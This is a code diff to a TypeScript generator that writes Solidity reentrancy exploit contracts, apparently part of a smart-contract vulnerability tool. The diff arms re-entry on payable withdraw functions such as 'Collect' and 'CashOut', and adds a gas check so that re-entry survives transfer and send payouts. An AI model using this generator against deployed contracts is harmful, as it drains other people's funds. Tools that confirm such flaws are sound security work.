@@ -53,7 +53,9 @@ export function profileLabel(profile: Profile): string {
 
 export function generateExploit(functions: TargetFunction[], profile: Profile): string {
   const payable = functions.filter((fn) => fn.payable);
-  const actions = functions.filter((fn) => !fn.payable);
+  // Payable functions are also actions, called without ETH after the deposits: old banks mark their
+  // withdraw (`Collect`, `CashOut`) payable, and re-entry is only armed for the actions (2026-12-08).
+  const actions = [...functions.filter((fn) => !fn.payable), ...payable];
   const setup = payable.map((fn) => `        (ok, ) = t.call{value: ${VALUE[profile.value]}}(${callData(fn, profile)});`);
   const act = actions.map((fn) => `            (ok, ) = t.call(${callData(fn, profile)});`);
   return `// SPDX-License-Identifier: MIT
@@ -65,12 +67,14 @@ contract Exploit {
     uint256 private depth;
     bytes private reentry;
 
+    // transfer() and send() forward only 2,300 gas: reading storage for re-entry would run out and
+    // revert the payout, so with that little gas just accept the ETH.
     receive() external payable {
-        _reenter();
+        if (gasleft() > 2300) _reenter();
     }
 
     fallback() external payable {
-        _reenter();
+        if (gasleft() > 2300) _reenter();
     }
 
     function _reenter() private {
